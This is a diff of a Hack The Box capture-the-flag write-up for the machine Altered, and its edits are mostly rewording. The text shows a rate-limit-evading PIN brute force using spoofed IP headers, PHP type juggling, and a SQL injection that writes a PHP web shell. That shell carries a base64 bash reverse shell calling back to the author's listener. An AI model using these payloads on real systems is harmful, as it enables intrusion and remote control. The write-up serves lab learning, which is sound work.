@@ -77,17 +77,17 @@ Let's examine the actual request and response in Burp because it's possible that
 
 ![reset request in Burp](./7.webp)
 
-I couldn't find it in the response, but I've done many password reset PortSwigger labs so let's just try brute-forcing it.
+I couldn't find it in the response, but I've done a lot of password reset PortSwigger labs, so let's just try brute-forcing it.
 
 ## Brute-forcing Admin Password Reset PIN
 
-Since we're gonna be sending up to 10,000 requests (0000-9999), we'll need to spoof the IP that we're requesting from or else we'll most likely get rate limited. Maybe not since this is an HTB machine, but it's worth practicing anyways for the sake of realism.
+Since we're gonna be sending up to 10,000 requests (0000-9999), we'll need to spoof the IP that we're requesting from or else we'll most likely get rate limited. Maybe not since this is a HTB machine, but it's worth practicing anyways for the sake of realism.
 
 First send that `POST /api/resettoken` to Intruder (CTRL+I) and select `Pitchfork attack`:
 
 ![sending resettoken to Intruder with Pitchfork](./8.webp)
 
-As the blurb above explains, a `Pitchfork` attack will iterate through each set in parallel, so if we need to test up to 10,000 pins we need at least 10,000 different IPs.
+As the blurb above explains, a `Pitchfork` attack will iterate through each set in parallel, so if we need to test up to 10,000 pins we'll need at least 10,000 different IPs.
 
 Let's just generate a list of all IPs in the range for 1.2.0.0/16 with this one-liner:
 
@@ -96,7 +96,7 @@ Let's just generate a list of all IPs in the range for 1.2.0.0/16 with this one-
 └─$ for c in {0..255}; do for d in {0..255}; do echo "1.2.$c.$d"; done; done > ips.txt 
 ```
 
-Now we need to add a header that indicates the originating IP. WAFs are different so we can attempt a few headers such as the following:
+Now we need to add a header that spoofs the originating IP. Every WAF handles this differently, so we can try a few headers until one sticks. These are some of the ones you can try:
 
 - `X-Forwarded-For`
 - `X-Real-IP`
@@ -118,19 +118,19 @@ X-Forwarded-For: §IP§
 name=admin&pin=§0000§
 ```
 
-For the `1 - IP` payload we need to select the ips.txt file that we generated and ensure that "URL-encode these characters" is **unchecked**, otherwise it'll encode the periods in the list and mess things up:
+For the `1 - IP` payload, we need to select the ips.txt file that we generated and ensure that "URL-encode these characters" is **unchecked**, otherwise it'll encode the periods in the list and mess our requests up:
 
 ![IP payload set from ips.txt with URL-encode unchecked](./9.webp)
 
-For the `2 - 0000` payload we need to select a Numbers list from 0000-9999, with the `Min integer digits` option set to 4:
+For the `2 - 0000` payload, we need to select a Numbers list from 0000-9999, with the `Min integer digits` option set to 4:
 
 ![PIN payload as 4-digit numbers 0000-9999](./10.webp)
 
-Now let's start the attack, and after some time sort for the length and we will find one that differs from the rest:
+Now let's start the attack. After some time, sort for the length and we will find one that differs from the rest:
 
 ![attack results sorted by length, outlier found](./11.webp)
 
-In this instance I got a successful hit for pin 6341, but if you're doing this lab it'll most certainly be different. If it's the same, go buy a lottery ticket.
+In this instance I got a successful hit for pin 6341, but if you're doing this lab it'll most certainly be different. If it's the same... go buy a lottery ticket.
 
 Next, right click the Request tab for the successful hit and select `Open response in browser`, then paste that into your browser:
 
@@ -146,7 +146,7 @@ Once authenticated, we see a player list with names and view profile links:
 
 ![internal dashboard player list](./14.webp)
 
-Clicking on one of the profiles, we see the following request and response in Burp:
+Clicking on one of the profiles, we see the following request and response pair in Burp:
 
 ![getprofile request and response in Burp](./15.webp)
 
@@ -166,7 +166,7 @@ It was at this point that I noticed a header in the request which I hadn't seen 
 X-Requested-With: XMLHttpRequest
 ```
 
-I did some research and it's a non-standard, client-set header that JavaScript libraries (jQuery's `$.ajax`, old Angular, etc.) automatically attach to AJAX requests. Since we know the framework is Laravel based on the cookie, the common implementation is something like:
+I did some research and it's a non-standard, client-set header that JavaScript libraries (jQuery's `$.ajax`, old Angular, etc.) automatically attach to AJAX requests. Since we know the framework is Laravel (look at the cookies), the common implementation is something like:
 
 ```
 if ($request->ajax()) {
@@ -192,12 +192,12 @@ We get a 422 error with JSON in the body asking for the id and secret. Let's try
 
 It's another way to get the original body, and this allows us control over the type sent which can enable a vulnerability called type juggling.
 
-Basically, PHP will **implicitly convert values of different types** so it can compare them. When a developer uses the **loose equality operator `==`** instead of the **strict `===`**, PHP coerces both sides to a common type *before* comparing:
+Basically, PHP will **implicitly convert values of different types** so it can compare them. When a developer uses the **loose equality operator `==`** instead of the **strict equality operator `===`**, PHP coerces both sides to a common type *before* comparing:
 
-- `==` → "are these equal *after* PHP mangles the types to match?"
-- `===` → "are these the same type **and** the same value?"
+- `==` -> "are these equal *after* PHP mangles the types to match?"
+- `===` -> "are these the same type **and** the same value?"
 
-> **Note:** The formatting is a little weird here. The loose operator is 2 equal signs and the strict is 3 equal signs if you couldn't tell.
+> **Note:** The formatting is a little weird here. The loose operator is 2 equal signs and the strict one is 3 equal signs if you couldn't tell.
 
 Being able to send the requests as JSON in the body is important because when the query is appended onto the URL like `?id=1&secret=…` it forces the value to be a string. But now that we can send JSON in the body, we can try different values such as:
 
@@ -312,7 +312,7 @@ Nice! Now let's just write a random PHP file that beacons back to our listener.
 
 This is very similar to another write-up that I did for Validation [`https://coreyfarley.com/posts/validation-htb/`].
 
-Let's just use a basic reverse shell payload:
+We can just use a basic reverse shell payload:
 
 ```
 bash -c 'bash -i >& /dev/tcp/10.10.14.239/53 0>&1'
@@ -326,7 +326,7 @@ Now let's base64 encode it so the special characters don't break the SQL query:
 YmFzaCAtYyAnYmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xNC4yMzkvNTMgMD4mMScK
 ```
 
-Now pipe that into a file with the `base64_decode()` function:
+Finally, pipe that into a file with the `base64_decode()` function:
 
 ```
 {"id":"555555 UNION SELECT 1,2,'<?php system(base64_decode(\"YmFzaCAtYyAnYmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xNC4yMzkvNTMgMD4mMScK\")); ?>' INTO OUTFILE '/srv/altered/public/829ycna927ye97a.php'-- -","secret":true}
@@ -344,7 +344,7 @@ Perfect! Now let's grab the user flag:
 
 ## Privilege Escalation
 
-Now let's enumerate some of the basics to try and find an avenue for priv esc.
+Now that we have a foothold, let's enumerate some of the basics to try and find an avenue for priv esc.
 
 After some manual enumeration of checking SUID binaries, `ps aux`, current user privs, etc. I couldn't find anything that stood out, so I downloaded linpeas over and ran that to help with my enumeration:
 
@@ -380,9 +380,9 @@ That's a fun touch to this machine, let's play!
 
 ![PAM-Wordle prompt on su](./36.webp)
 
-This was actually not fun at all and a huge PITA. Almost every word I tried was invalid and I had to ask Claude what the correct word was because I've never heard of ngrok before.
+This was actually not fun at all and a huge PITA. Almost every word I tried was invalid and I had to have AI help me guess what the correct word was because I've never heard of ngrok before.
 
-Now just grab the flag and we're all done:
+Grab the flag and we're all done:
 
 ![root flag](./37.webp)
 
